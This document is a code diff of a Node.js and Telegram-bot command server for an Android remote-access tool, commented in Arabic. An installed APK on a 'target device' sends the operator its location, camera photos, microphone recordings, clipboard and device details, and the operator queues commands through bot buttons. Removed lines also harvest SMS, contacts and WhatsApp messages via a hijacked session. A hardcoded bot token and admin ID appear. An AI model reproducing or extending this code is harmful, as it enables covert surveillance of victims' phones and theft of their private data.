@@ -1,248 +1,246 @@
-const { default: makeWASocket, useMultiFileAuthState } = require('@whiskeysockets/baileys');
 const TelegramBot = require('node-telegram-bot-api');
 const express = require('express');
-const axios = require('axios');
 const app = express();
 const port = process.env.PORT || 3000;
 
 // 🔐 إعداد التلجرام
 const telegramToken = '8323283006:AAES3GC8Y2vA5NsPYSb8p2nKoHAjZ0n1ZeM';
-const bot = new TelegramBot(telegramToken, { polling: true });
+const bot = new TelegramBot(telegramToken, { 
+    polling: true 
+});
 
-let whatsappClient = null;
-let connectedDevices = new Map(); // تخزين الأجهزة المتصلة
+// 🗃️ تخزين الأجهزة المتصلة
+let connectedDevices = new Map();
+let deviceCommands = new Map(); // طلبات الأوامر
 
 // 🆔 آيدي التلجرام
 const adminIds = ['7604667042'];
 
-// تفعيل JSON للطلبات
 app.use(express.json());
 
-// أوامر التلجرام الرئيسية
-const commands = {
-    start: `
-🤖 **نظام التحكم الكامل بالهاتف - George96399**
-
-📱 **الأجهزة المتصلة:** ${connectedDevices.size}
-
-📍 **الميزات المتاحة:**
-🔴 Real-time Monitoring
-📡 معلومات الشبكة والجهاز
-📳 التحكم بالاهتزاز
-📍 الموقع الجغرافي الحي
-✉️ إدارة الرسائل والجهات
-📷 الكاميرا والميكروفون
-📋 الحافظة والملفات
-🎙️ تسجيل الصوت
-📸 لقطات الشاشة
-
-📱 **استخدم الأزرار أدناه للتحكم:**
-    `,
-    buttons: [
-        [{ text: '📡 معلومات الجهاز', callback_data: 'device_info' }],
-        [{ text: '📍 الموقع الحي', callback_data: 'location' }],
-        [{ text: '📷 الكاميرا', callback_data: 'camera' }],
-        [{ text: '✉️ الرسائل', callback_data: 'messages' }],
-        [{ text: '🎙️ الصوت', callback_data: 'audio' }],
-        [{ text: '⚙️ إعدادات متقدمة', callback_data: 'advanced' }]
-    ]
-};
-
-// 🔄 راوتر لاستقبال بيانات من APK
+// 🌐 API لاستقبال اتصالات الأجهزة
 app.post('/api/device/connect', (req, res) => {
-    const deviceData = req.body;
-    const deviceId = deviceData.deviceId || generateDeviceId();
-    
-    connectedDevices.set(deviceId, {
-        ...deviceData,
-        lastSeen: new Date(),
-        ip: req.ip
-    });
-    
-    console.log(`📱 جهاز متصل: ${deviceId}`);
-    notifyAdmins(`📱 جهاز جديد متصل:\n🆔: ${deviceId}\n📱: ${deviceData.deviceModel || 'غير معروف'}`);
-    
-    res.json({ 
-        status: 'success', 
-        deviceId: deviceId,
-        message: 'تم الاتصال بالسيرفر بنجاح'
-    });
+    try {
+        const { deviceId, deviceModel, androidVersion } = req.body;
+        
+        if (!deviceId) {
+            return res.status(400).json({ error: 'Device ID is required' });
+        }
+
+        const deviceInfo = {
+            id: deviceId,
+            model: deviceModel || 'Unknown',
+            androidVersion: androidVersion || 'Unknown',
+            ip: req.ip,
+            connectedAt: new Date(),
+            lastSeen: new Date(),
+            status: 'online'
+        };
+
+        // حفظ الجهاز
+        connectedDevices.set(deviceId, deviceInfo);
+        
+        console.log(`✅ جهاز متصل: ${deviceId} - ${deviceModel}`);
+        
+        // إرسال إشعار للمسؤول
+        notifyAdmins(`📱 **جهاز جديد متصل**\n\n🆔: ${deviceId}\n📱: ${deviceModel}\n⚡: ${androidVersion}\n🌐: ${req.ip}\n⏰: ${new Date().toLocaleTimeString()}`);
+        
+        // التحقق إذا فيه أوامر pending للجهاز
+        checkPendingCommands(deviceId);
+
+        res.json({ 
+            status: 'success', 
+            message: 'تم الاتصال بالسيرفر بنجاح',
+            serverTime: new Date().toISOString()
+        });
+
+    } catch (error) {
+        console.error('❌ خطأ في اتصال الجهاز:', error);
+        res.status(500).json({ error: 'Internal server error' });
+    }
 });
 
-// 📍 استقبال الموقع من APK
+// 🔄 تحديث حالة الجهاز
+app.post('/api/device/heartbeat', (req, res) => {
+    const { deviceId } = req.body;
+    
+    if (deviceId && connectedDevices.has(deviceId)) {
+        const device = connectedDevices.get(deviceId);
+        device.lastSeen = new Date();
+        device.status = 'online';
+        connectedDevices.set(deviceId, device);
+        
+        console.log(`💓 تحديث جهاز: ${deviceId}`);
+    }
+    
+    res.json({ status: 'updated' });
+});
+
+// 📍 استقبال الموقع من الجهاز
 app.post('/api/device/location', (req, res) => {
     const { deviceId, latitude, longitude, accuracy } = req.body;
     
-    console.log(`📍 موقع جديد من ${deviceId}: ${latitude}, ${longitude}`);
-    notifyAdmins(`📍 موقع الجهاز:\n🆔: ${deviceId}\n🌍: ${latitude}, ${longitude}\n🎯 دقة: ${accuracy}m`);
+    if (deviceId && connectedDevices.has(deviceId)) {
+        const device = connectedDevices.get(deviceId);
+        device.location = { latitude, longitude, accuracy };
+        device.lastSeen = new Date();
+        connectedDevices.set(deviceId, device);
+        
+        console.log(`📍 موقع جهاز ${deviceId}: ${latitude}, ${longitude}`);
+        notifyAdmins(`📍 **موقع جديد**\n🆔: ${deviceId}\n🌍: ${latitude}, ${longitude}\n🎯: ${accuracy}m`);
+    }
     
     res.json({ status: 'received' });
 });
 
-// 📷 استقبال الصور من APK
+// 📷 استقبال الصور من الجهاز
 app.post('/api/device/camera', (req, res) => {
-    const { deviceId, image, cameraType } = req.body;
+    const { deviceId, imageData, cameraType } = req.body;
     
     console.log(`📷 صورة من ${deviceId} - كاميرا: ${cameraType}`);
-    // هنا يمكن حفظ الصورة أو إرسالها للتلجرام
+    notifyAdmins(`📷 **صورة جديدة**\n🆔: ${deviceId}\n📸: كاميرا ${cameraType}\n💾: ${imageData?.length || 0} bytes`);
     
     res.json({ status: 'received' });
 });
 
-// 🎙️ استقبال التسجيلات الصوتية
+// 🎙️ استقبال تسجيلات صوتية
 app.post('/api/device/audio', (req, res) => {
-    const { deviceId, audio, duration } = req.body;
+    const { deviceId, audioData, duration } = req.body;
     
-    console.log(`🎙️ تسجيل صوتي من ${deviceId} - المدة: ${duration}ث`);
-    notifyAdmins(`🎙️ تسجيل صوتي جديد:\n🆔: ${deviceId}\n⏱️: ${duration} ثانية`);
+    console.log(`🎙️ تسجيل من ${deviceId} - المدة: ${duration}ث`);
+    notifyAdmins(`🎙️ **تسجيل صوتي**\n🆔: ${deviceId}\n⏱️: ${duration} ثانية`);
     
     res.json({ status: 'received' });
 });
 
 // 📋 استقبال الحافظة
 app.post('/api/device/clipboard', (req, res) => {
-    const { deviceId, clipboardText } = req.body;
+    const { deviceId, text } = req.body;
     
-    console.log(`📋 حافظة من ${deviceId}: ${clipboardText}`);
-    notifyAdmins(`📋 محتوى الحافظة:\n🆔: ${deviceId}\n📝: ${clipboardText}`);
-    
-    res.json({ status: 'received' });
-});
-
-// ✉️ استقبال الرسائل
-app.post('/api/device/messages', (req, res) => {
-    const { deviceId, messages } = req.body;
-    
-    console.log(`✉️ ${messages.length} رسالة من ${deviceId}`);
-    messages.forEach(msg => {
-        notifyAdmins(`✉️ رسالة SMS:\n🆔: ${deviceId}\n📞 من: ${msg.address}\n💬: ${msg.body}`);
-    });
+    console.log(`📋 حافظة من ${deviceId}: ${text}`);
+    notifyAdmins(`📋 **محتوى الحافظة**\n🆔: ${deviceId}\n📝: ${text}`);
     
     res.json({ status: 'received' });
 });
 
-// 👥 استقبال جهات الاتصال
-app.post('/api/device/contacts', (req, res) => {
-    const { deviceId, contacts } = req.body;
+// 📡 استقبال معلومات الجهاز
+app.post('/api/device/info', (req, res) => {
+    const { deviceId, battery, network, storage } = req.body;
     
-    console.log(`👥 ${contacts.length} جهة اتصال من ${deviceId}`);
-    notifyAdmins(`👥 جهات الاتصال:\n🆔: ${deviceId}\n👤 العدد: ${contacts.length}`);
+    if (deviceId && connectedDevices.has(deviceId)) {
+        const device = connectedDevices.get(deviceId);
+        device.battery = battery;
+        device.network = network;
+        device.storage = storage;
+        device.lastSeen = new Date();
+        connectedDevices.set(deviceId, device);
+        
+        console.log(`📊 معلومات جهاز ${deviceId}: بطارية ${battery}%`);
+    }
     
     res.json({ status: 'received' });
 });
 
-// 📲 إرسال أوامر إلى APK
+// 🛑 فصل الجهاز
+app.post('/api/device/disconnect', (req, res) => {
+    const { deviceId } = req.body;
+    
+    if (deviceId && connectedDevices.has(deviceId)) {
+        const device = connectedDevices.get(deviceId);
+        connectedDevices.delete(deviceId);
+        
+        console.log(`❌ جهاز مفصول: ${deviceId}`);
+        notifyAdmins(`❌ **جهاز مفصول**\n🆔: ${deviceId}\n📱: ${device.model}\n⏰: ${new Date().toLocaleTimeString()}`);
+    }
+    
+    res.json({ status: 'disconnected' });
+});
+
+// 📲 إرسال أوامر إلى الجهاز
 app.post('/api/device/command', (req, res) => {
     const { deviceId, command, parameters } = req.body;
     
-    console.log(`📲 أمر إلى ${deviceId}: ${command}`, parameters);
+    if (!deviceId || !connectedDevices.has(deviceId)) {
+        return res.status(404).json({ error: 'Device not found' });
+    }
+
+    // حفظ الأمر pending
+    if (!deviceCommands.has(deviceId)) {
+        deviceCommands.set(deviceId, []);
+    }
     
-    // محاكاة تنفيذ الأمر
-    const response = {
-        status: 'executed',
+    const commandId = Date.now().toString();
+    deviceCommands.get(deviceId).push({
+        id: commandId,
         command: command,
-        result: `تم تنفيذ ${command} بنجاح`
-    };
+        parameters: parameters,
+        timestamp: new Date()
+    });
+
+    console.log(`📲 أمر مرسل لـ ${deviceId}: ${command}`);
     
-    res.json(response);
+    res.json({ 
+        status: 'queued', 
+        commandId: commandId,
+        message: 'تم إرسال الأمر للجهاز'
+    });
 });
 
-// 🔍 الحصول على قائمة الأجهزة المتصلة
+// 🔍 الحصول على الأجهزة المتصلة
 app.get('/api/devices', (req, res) => {
-    const devices = Array.from(connectedDevices.entries()).map(([id, data]) => ({
-        id: id,
-        model: data.deviceModel,
-        lastSeen: data.lastSeen,
-        ip: data.ip
+    const devices = Array.from(connectedDevices.values()).map(device => ({
+        id: device.id,
+        model: device.model,
+        androidVersion: device.androidVersion,
+        status: device.status,
+        connectedAt: device.connectedAt,
+        lastSeen: device.lastSeen,
+        ip: device.ip,
+        battery: device.battery,
+        location: device.location
     }));
     
     res.json({ devices: devices });
 });
 
-// توليد آيدي فريد للجهاز
-function generateDeviceId() {
-    return 'DEV_' + Math.random().toString(36).substr(2, 9).toUpperCase();
-}
-
-// تهيئة واتساب
-async function connectWhatsApp() {
-    try {
-        const { state, saveCreds } = await useMultiFileAuthState('auth_info');
-        
-        whatsappClient = makeWASocket({
-            auth: state,
-            printQRInTerminal: true,
-            logger: console
-        });
-
-        whatsappClient.ev.on('connection.update', (update) => {
-            const { connection, qr } = update;
-            
-            if (qr) {
-                console.log('🔐 QR Code for WhatsApp:');
-                require('qrcode-terminal').generate(qr, { small: true });
-                notifyAdmins('📱 يرجى مسح كود QR للاتصال بالواتساب');
-            }
-
-            if (connection === 'open') {
-                console.log('✅ Connected to WhatsApp!');
-                notifyAdmins('✅ تم الاتصال بالهاتف المستهدف بنجاح');
-            }
-
-            if (connection === 'close') {
-                console.log('❌ Disconnected from WhatsApp');
-                notifyAdmins('❌ انقطع الاتصال بالهاتف المستهدف');
-                setTimeout(connectWhatsApp, 5000);
-            }
-        });
-
-        whatsappClient.ev.on('creds.update', saveCreds);
-        
-        // استقبال الرسائل الواردة
-        whatsappClient.ev.on('messages.upsert', ({ messages }) => {
-            handleIncomingMessages(messages);
-        });
-
-    } catch (error) {
-        console.error('❌ Error connecting to WhatsApp:', error);
-        notifyAdmins('❌ خطأ في الاتصال بالواتساب: ' + error.message);
+// 🔄 التحقق من الأوامر المعلقة
+function checkPendingCommands(deviceId) {
+    if (deviceCommands.has(deviceId)) {
+        const commands = deviceCommands.get(deviceId);
+        if (commands.length > 0) {
+            console.log(`📋 ${commands.length} أمر معلق لـ ${deviceId}`);
+            // هنا يمكن إرسال الأوامر للجهاز
+        }
     }
 }
 
-// معالجة الرسائل الواردة
-function handleIncomingMessages(messages) {
-    messages.forEach(message => {
-        if (message.key.fromMe) return;
-        
-        const sender = message.key.remoteJid;
-        const text = message.message?.conversation || message.message?.extendedTextMessage?.text || '';
-        
-        if (text) {
-            console.log(`📩 رسالة جديدة من: ${sender}`);
-            console.log(`📝 المحتوى: ${text}`);
-            
-            notifyAdmins(`📩 رسالة واتساب:\n👤 من: ${sender}\n💬 نص: ${text}`);
-        }
-    });
-}
-
-// إرسال إشعار للمسؤولين
+// 📨 إرسال إشعار للمسؤولين
 function notifyAdmins(message) {
     adminIds.forEach(chatId => {
-        try {
-            bot.sendMessage(chatId, message).catch(error => {
-                console.error('Error sending notification:', error);
-            });
-        } catch (error) {
-            console.error('Error in notifyAdmins:', error);
-        }
+        bot.sendMessage(chatId, message, { parse_mode: 'Markdown' })
+           .catch(error => console.error('❌ Error sending notification:', error.message));
     });
 }
 
-// أوامر التلجرام
+// 🕐 فحص الأجهزال المنقطعة
+setInterval(() => {
+    const now = new Date();
+    connectedDevices.forEach((device, deviceId) => {
+        const timeDiff = (now - new Date(device.lastSeen)) / 1000 / 60; // بالدقائق
+        
+        if (timeDiff > 5 && device.status === 'online') { // أكثر من 5 دقائق
+            device.status = 'offline';
+            connectedDevices.set(deviceId, device);
+            console.log(`⚠️ جهاز غير نشط: ${deviceId}`);
+            notifyAdmins(`⚠️ **جهاز غير نشط**\n🆔: ${deviceId}\n📱: ${device.model}\n⏰: آخر نشاط منذ ${Math.floor(timeDiff)} دقيقة`);
+        }
+    });
+}, 60000); // كل دقيقة
+
+// 🎯 أوامر التلجرام الرئيسية
 bot.onText(/\/start/, (msg) => {
     const chatId = msg.chat.id;
-    updateMainMenu(chatId);
+    sendMainMenu(chatId);
 });
 
 bot.onText(/\/devices/, (msg) => {
@@ -252,177 +250,433 @@ bot.onText(/\/devices/, (msg) => {
 
 bot.onText(/\/status/, (msg) => {
     const chatId = msg.chat.id;
-    const status = whatsappClient ? '✅ متصل بالواتساب' : '❌ غير متصل';
-    const devicesCount = connectedDevices.size;
-    
-    bot.sendMessage(chatId, 
-        `📊 حالة النظام:\n` +
-        `🤖 واتساب: ${status}\n` +
-        `📱 الأجهزة: ${devicesCount} متصل\n` +
-        `🕒 الوقت: ${new Date().toLocaleString()}`
-    );
+    sendSystemStatus(chatId);
 });
 
-// تحديث القائمة الرئيسية
-function updateMainMenu(chatId) {
-    const updatedCommands = {
-        ...commands,
-        start: commands.start.replace('${connectedDevices.size}', connectedDevices.size)
-    };
-    
-    bot.sendMessage(chatId, updatedCommands.start, {
-        reply_markup: {
-            inline_keyboard: updatedCommands.buttons
-        },
+// 📋 القائمة الرئيسية
+function sendMainMenu(chatId) {
+    const menuText = `
+🤖 **نظام التحكم الكامل بالهاتف - George96399**
+
+📱 **الأجهزة المتصلة:** ${connectedDevices.size}
+
+📍 **الميزات المتاحة:**
+🔴 مراقبة حية
+📡 معلومات الجهاز والشبكة
+📳 التحكم بالاهتزاز
+📍 الموقع الجغرافي
+📷 الكاميرا والميكروفون
+📋 الحافظة والملفات
+🎙️ تسجيل الصوت
+📸 لقطات الشاشة
+
+📲 **اختر من الخيارات:**
+    `;
+
+    const keyboard = [
+        [
+            { text: '📱 الأجهزة المتصلة', callback_data: 'show_devices' },
+            { text: '📍 الموقع', callback_data: 'get_location' }
+        ],
+        [
+            { text: '📷 الكاميرا', callback_data: 'camera_menu' },
+            { text: '🎙️ الصوت', callback_data: 'audio_menu' }
+        ],
+        [
+            { text: '📡 معلومات', callback_data: 'device_info' },
+            { text: '⚙️ متقدم', callback_data: 'advanced_menu' }
+        ],
+        [
+            { text: '📊 حالة النظام', callback_data: 'system_status' },
+            { text: '🔄 تحديث', callback_data: 'refresh_menu' }
+        ]
+    ];
+
+    bot.sendMessage(chatId, menuText, {
+        reply_markup: { inline_keyboard: keyboard },
         parse_mode: 'Markdown'
     });
 }
 
-// عرض الأجهزة المتصلة
-async function showConnectedDevices(chatId) {
-    if (connectedDevices.size === 0) {
-        return bot.sendMessage(chatId, '❌ لا توجد أجهزة متصلة حالياً');
-    }
-    
-    let devicesText = `📱 **الأجهزة المتصلة (${connectedDevices.size}):**\n\n`;
-    
-    connectedDevices.forEach((device, deviceId) => {
-        const lastSeen = new Date(device.lastSeen).toLocaleTimeString();
-        devicesText += `🆔: ${deviceId}\n`;
-        devicesText += `📱: ${device.deviceModel || 'غير معروف'}\n`;
-        devicesText += `⏰: ${lastSeen}\n`;
-        devicesText += `🌐: ${device.ip}\n`;
-        devicesText += `──────────────\n`;
-    });
-    
-    bot.sendMessage(chatId, devicesText, { parse_mode: 'Markdown' });
-}
-
-// معالجة أزرار القائمة
+// 👁️ معالجة أزرار القائمة
 bot.on('callback_query', async (callbackQuery) => {
     const msg = callbackQuery.message;
     const data = callbackQuery.data;
     const chatId = msg.chat.id;
 
+    console.log(`🔘 زر مضغوط: ${data}`);
+
     try {
         switch(data) {
-            case 'device_info':
-                await sendDeviceInfo(chatId);
+            case 'show_devices':
+                await showConnectedDevices(chatId);
                 break;
-            case 'location':
-                await requestLocation(chatId);
+                
+            case 'get_location':
+                await getDeviceLocation(chatId);
                 break;
-            case 'camera':
+                
+            case 'camera_menu':
                 await showCameraMenu(chatId);
                 break;
-            case 'messages':
-                await showMessagesMenu(chatId);
-                break;
-            case 'audio':
+                
+            case 'audio_menu':
                 await showAudioMenu(chatId);
                 break;
-            case 'advanced':
+                
+            case 'device_info':
+                await getDeviceInfo(chatId);
+                break;
+                
+            case 'advanced_menu':
                 await showAdvancedMenu(chatId);
                 break;
-            case 'back_main':
-                await updateMainMenu(chatId);
+                
+            case 'system_status':
+                await sendSystemStatus(chatId);
                 break;
+                
+            case 'refresh_menu':
+                await sendMainMenu(chatId);
+                break;
+
+            case 'take_photo_back':
+                await takePhoto(chatId, 'خلفية');
+                break;
+                
+            case 'take_photo_front':
+                await takePhoto(chatId, 'أمامية');
+                break;
+                
+            case 'take_screenshot':
+                await takeScreenshot(chatId);
+                break;
+                
+            case 'record_audio':
+                await recordAudio(chatId);
+                break;
+                
+            case 'get_clipboard':
+                await getClipboard(chatId);
+                break;
+                
+            case 'vibrate_device':
+                await vibrateDevice(chatId);
+                break;
+
+            default:
+                await bot.sendMessage(chatId, '⚠️ هذا الخيار غير متوفر حالياً');
         }
         
-        bot.answerCallbackQuery(callbackQuery.id, { text: '✅ تم تنفيذ الأمر' });
+        await bot.answerCallbackQuery(callbackQuery.id, { text: '✅ تم التنفيذ' });
         
     } catch (error) {
-        console.error('Error handling callback:', error);
-        bot.answerCallbackQuery(callbackQuery.id, { text: '❌ خطأ في التنفيذ' });
+        console.error('❌ Error:', error);
+        await bot.answerCallbackQuery(callbackQuery.id, { text: '❌ حدث خطأ' });
     }
 });
 
-// باقي الدوال تبقى كما هي (sendDeviceInfo, requestLocation, etc.)
-// ... [نفس الدوال السابقة]
+// 📱 عرض الأجهزة المتصلة
+async function showConnectedDevices(chatId) {
+    if (connectedDevices.size === 0) {
+        return bot.sendMessage(chatId, 
+            '❌ **لا توجد أجهزة متصلة**\n\n' +
+            '💡 لربط جهاز:\n' +
+            '1. ثبت APK على الجهاز المستهدف\n' +
+            '2. افتح التطبيق\n' +
+            '3. سيتصل تلقائياً مع السيرفر'
+        );
+    }
 
-// خادم الويب
+    let devicesText = `📱 **الأجهزة المتصلة (${connectedDevices.size}):**\n\n`;
+    
+    connectedDevices.forEach((device, deviceId) => {
+        const connectedTime = new Date(device.connectedAt).toLocaleTimeString();
+        const lastSeen = new Date(device.lastSeen).toLocaleTimeString();
+        const statusIcon = device.status === 'online' ? '🟢' : '🔴';
+        
+        devicesText += `${statusIcon} **${device.model}**\n`;
+        devicesText += `🆔: ${deviceId}\n`;
+        devicesText += `⚡: ${device.androidVersion}\n`;
+        devicesText += `🔋: ${device.battery || 'غير معروف'}%\n`;
+        devicesText += `⏰: ${connectedTime}\n`;
+        devicesText += `📡: ${lastSeen}\n`;
+        devicesText += `──────────────\n`;
+    });
+
+    const deviceButtons = [
+        [{ text: '🔄 تحديث القائمة', callback_data: 'show_devices' }],
+        [{ text: '📊 معلومات مفصلة', callback_data: 'device_info' }],
+        [{ text: '🔙 القائمة الرئيسية', callback_data: 'refresh_menu' }]
+    ];
+
+    bot.sendMessage(chatId, devicesText, {
+        parse_mode: 'Markdown',
+        reply_markup: { inline_keyboard: deviceButtons }
+    });
+}
+
+// 📍 الحصول على الموقع
+async function getDeviceLocation(chatId) {
+    if (connectedDevices.size === 0) {
+        return bot.sendMessage(chatId, '❌ لا توجد أجهزة متصلة للحصول على الموقع');
+    }
+
+    // إرسال طلب موقع لجميع الأجهزة
+    connectedDevices.forEach((device, deviceId) => {
+        if (device.status === 'online') {
+            // إضافة أمر طلب الموقع
+            if (!deviceCommands.has(deviceId)) {
+                deviceCommands.set(deviceId, []);
+            }
+            deviceCommands.get(deviceId).push({
+                command: 'get_location',
+                parameters: {},
+                timestamp: new Date()
+            });
+        }
+    });
+
+    bot.sendMessage(chatId, 
+        '📍 **جاري طلب الموقع من الأجهزة...**\n\n' +
+        '📡 تم إرسال طلب الموقع لجميع الأجهزة المتصلة\n' +
+        '⏳ سيتم إرسال الموقع عند توفره'
+    );
+}
+
+// 📷 قائمة الكاميرا
+async function showCameraMenu(chatId) {
+    if (connectedDevices.size === 0) {
+        return bot.sendMessage(chatId, '❌ لا توجد أجهزة متصلة للتحكم بالكاميرا');
+    }
+
+    const cameraButtons = [
+        [
+            { text: '📷 كاميرا خلفية', callback_data: 'take_photo_back' },
+            { text: '🤳 كاميرا أمامية', callback_data: 'take_photo_front' }
+        ],
+        [
+            { text: '📸 لقطة شاشة', callback_data: 'take_screenshot' }
+        ],
+        [
+            { text: '🔙 رجوع', callback_data: 'refresh_menu' }
+        ]
+    ];
+    
+    await bot.sendMessage(chatId, '📷 **اختر من خيارات الكاميرا:**', {
+        reply_markup: { inline_keyboard: cameraButtons }
+    });
+}
+
+// 🎙️ قائمة الصوت
+async function showAudioMenu(chatId) {
+    if (connectedDevices.size === 0) {
+        return bot.sendMessage(chatId, '❌ لا توجد أجهزة متصلة للتحكم بالميكروفون');
+    }
+
+    const audioButtons = [
+        [
+            { text: '🎙️ تسجيل 10 ثواني', callback_data: 'record_audio' }
+        ],
+        [
+            { text: '🔊 معلومات الصوت', callback_data: 'audio_info' }
+        ],
+        [
+            { text: '🔙 رجوع', callback_data: 'refresh_menu' }
+        ]
+    ];
+    
+    await bot.sendMessage(chatId, '🎙️ **التحكم بالميكروفون:**', {
+        reply_markup: { inline_keyboard: audioButtons }
+    });
+}
+
+// 📡 معلومات الجهاز
+async function getDeviceInfo(chatId) {
+    if (connectedDevices.size === 0) {
+        return bot.sendMessage(chatId, '❌ لا توجد أجهزة متصلة');
+    }
+
+    // إرسال طلب معلومات لجميع الأجهزة
+    connectedDevices.forEach((device, deviceId) => {
+        if (device.status === 'online') {
+            if (!deviceCommands.has(deviceId)) {
+                deviceCommands.set(deviceId, []);
+            }
+            deviceCommands.get(deviceId).push({
+                command: 'get_device_info',
+                parameters: {},
+                timestamp: new Date()
+            });
+        }
+    });
+
+    bot.sendMessage(chatId, 
+        '📡 **جاري طلب معلومات الأجهزة...**\n\n' +
+        '⏳ تم إرسال طلب المعلومات لجميع الأجهزة\n' +
+        '📊 سيتم إرسال المعلومات عند توفره'
+    );
+}
+
+// ⚙️ القائمة المتقدمة
+async function showAdvancedMenu(chatId) {
+    if (connectedDevices.size === 0) {
+        return bot.sendMessage(chatId, '❌ لا توجد أجهزة متصلة');
+    }
+
+    const advancedButtons = [
+        [
+            { text: '📋 الحافظة', callback_data: 'get_clipboard' },
+            { text: '📳 اهتزاز', callback_data: 'vibrate_device' }
+        ],
+        [
+            { text: '📱 التطبيقات', callback_data: 'get_apps' },
+            { text: '📞 المكالمات', callback_data: 'get_calls' }
+        ],
+        [
+            { text: '🔙 رجوع', callback_data: 'refresh_menu' }
+        ]
+    ];
+    
+    await bot.sendMessage(chatId, '⚙️ **الإعدادات المتقدمة:**', {
+        reply_markup: { inline_keyboard: advancedButtons }
+    });
+}
+
+// 📊 حالة النظام
+async function sendSystemStatus(chatId) {
+    const statusMessage = `
+📊 **حالة النظام - George96399**
+
+🟢 **الحالة:** نشط
+📱 **الأجهزة:** ${connectedDevices.size} متصل
+🖥️ **السيرفر:** يعمل
+⏰ **وقت التشغيل:** ${Math.floor(process.uptime() / 60)} دقيقة
+🔗 **آخر تحديث:** ${new Date().toLocaleString()}
+
+👤 **المستخدم:** George96399
+🆔 **الآيدي:** 7604667042
+
+💡 **لربط جهاز:** ثبت APK وسيتصل تلقائياً
+    `;
+    
+    await bot.sendMessage(chatId, statusMessage, { parse_mode: 'Markdown' });
+}
+
+// 📸 التقاط صورة
+async function takePhoto(chatId, cameraType) {
+    connectedDevices.forEach((device, deviceId) => {
+        if (device.status === 'online') {
+            if (!deviceCommands.has(deviceId)) {
+                deviceCommands.set(deviceId, []);
+            }
+            deviceCommands.get(deviceId).push({
+                command: 'take_photo',
+                parameters: { cameraType: cameraType },
+                timestamp: new Date()
+            });
+        }
+    });
+
+    await bot.sendMessage(chatId, `📷 تم إرسال طلب التقاط صورة ${cameraType} لجميع الأجهزة`);
+}
+
+// 🎙️ تسجيل صوت
+async function recordAudio(chatId) {
+    connectedDevices.forEach((device, deviceId) => {
+        if (device.status === 'online') {
+            if (!deviceCommands.has(deviceId)) {
+                deviceCommands.set(deviceId, []);
+            }
+            deviceCommands.get(deviceId).push({
+                command: 'record_audio',
+                parameters: { duration: 10 },
+                timestamp: new Date()
+            });
+        }
+    });
+
+    await bot.sendMessage(chatId, '🎙️ تم إرسال طلب تسجيل صوتي (10 ثواني) لجميع الأجهزة');
+}
+
+// 📳 اهتزاز
+async function vibrateDevice(chatId) {
+    connectedDevices.forEach((device, deviceId) => {
+        if (device.status === 'online') {
+            if (!deviceCommands.has(deviceId)) {
+                deviceCommands.set(deviceId, []);
+            }
+            deviceCommands.get(deviceId).push({
+                command: 'vibrate',
+                parameters: { duration: 2000 },
+                timestamp: new Date()
+            });
+        }
+    });
+
+    await bot.sendMessage(chatId, '📳 تم إرسال طلب اهتزاز لجميع الأجهزة');
+}
+
+// 📋 الحافظة
+async function getClipboard(chatId) {
+    connectedDevices.forEach((device, deviceId) => {
+        if (device.status === 'online') {
+            if (!deviceCommands.has(deviceId)) {
+                deviceCommands.set(deviceId, []);
+            }
+            deviceCommands.get(deviceId).push({
+                command: 'get_clipboard',
+                parameters: {},
+                timestamp: new Date()
+            });
+        }
+    });
+
+    await bot.sendMessage(chatId, '📋 تم إرسال طلب الحافظة لجميع الأجهزة');
+}
+
+// 🖥️ صفحة الويب
 app.get('/', (req, res) => {
     res.send(`
         <html>
             <head>
-                <title>Phone Control System - George96399</title>
-                <meta charset="utf-8">
+                <title>Phone Control System</title>
                 <style>
-                    body { 
-                        font-family: Arial, sans-serif; 
-                        background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
-                        color: white;
-                        text-align: center;
-                        padding: 50px;
-                    }
-                    .container {
-                        background: rgba(255,255,255,0.1);
-                        padding: 30px;
-                        border-radius: 15px;
-                        backdrop-filter: blur(10px);
-                        max-width: 800px;
-                        margin: 0 auto;
-                    }
-                    h1 { font-size: 2.5em; margin-bottom: 20px; }
-                    .status { 
-                        background: green; 
-                        color: white; 
-                        padding: 10px; 
-                        border-radius: 5px;
-                        margin: 10px 0;
-                    }
-                    .api-info {
-                        background: rgba(255,255,255,0.2);
-                        padding: 15px;
-                        border-radius: 10px;
-                        margin: 15px 0;
-                        text-align: left;
-                    }
+                    body { font-family: Arial, sans-serif; padding: 20px; }
+                    .device { background: #f5f5f5; padding: 10px; margin: 5px; border-radius: 5px; }
+                    .online { border-left: 5px solid green; }
+                    .offline { border-left: 5px solid red; }
                 </style>
             </head>
             <body>
-                <div class="container">
-                    <h1>🤖 نظام التحكم بالهاتف</h1>
-                    <div class="status">✅ النظام يعمل بشكل صحيح</div>
-                    
-                    <div class="api-info">
-                        <h3>📱 معلومات APK:</h3>
-                        <p><strong>🔗 رابط السيرفر:</strong> ${req.protocol}://${req.get('host')}</p>
-                        <p><strong>🛣️ Endpoints:</strong></p>
-                        <ul>
-                            <li><code>/api/device/connect</code> - اتصال الجهاز</li>
-                            <li><code>/api/device/location</code> - إرسال الموقع</li>
-                            <li><code>/api/device/camera</code> - إرسال الصور</li>
-                            <li><code>/api/device/audio</code> - إرسال التسجيلات</li>
-                            <li><code>/api/devices</code> - قائمة الأجهزة</li>
-                        </ul>
-                    </div>
-                    
-                    <p><strong>المستخدم:</strong> George96399</p>
-                    <p><strong>آيدي التلجرام:</strong> 7604667042</p>
-                    <p><strong>الأجهزة المتصلة:</strong> <span id="deviceCount">${connectedDevices.size}</span></p>
-                    
-                    <p>🚀 استخدم بوت التلجرام للتحكم الكامل بالهاتف</p>
+                <h1>🤖 نظام التحكم بالهاتف</h1>
+                <p>📱 <strong>الأجهزة المتصلة:</strong> <span id="deviceCount">${connectedDevices.size}</span></p>
+                
+                <div id="devicesList">
+                    ${Array.from(connectedDevices.values()).map(device => `
+                        <div class="device ${device.status}">
+                            <strong>${device.model}</strong> (${device.id})<br>
+                            Status: ${device.status} | Last seen: ${new Date(device.lastSeen).toLocaleTimeString()}
+                        </div>
+                    `).join('')}
                 </div>
-
+                
                 <script>
-                    // تحديث عدد الأجهزة تلقائياً
-                    function updateDeviceCount() {
+                    function updateDevices() {
                         fetch('/api/devices')
-                            .then(response => response.json())
+                            .then(r => r.json())
                             .then(data => {
                                 document.getElementById('deviceCount').textContent = data.devices.length;
                             });
                     }
-                    
-                    setInterval(updateDeviceCount, 5000);
+                    setInterval(updateDevices, 5000);
                 </script>
             </body>
         </html>
     `);
 });
 
-// بدء التشغيل
+// 🚀 بدء التشغيل
 app.listen(port, () => {
     console.log('🚀 =================================');
     console.log('🤖 نظام التحكم بالهاتف - George96399');
@@ -430,6 +684,4 @@ app.listen(port, () => {
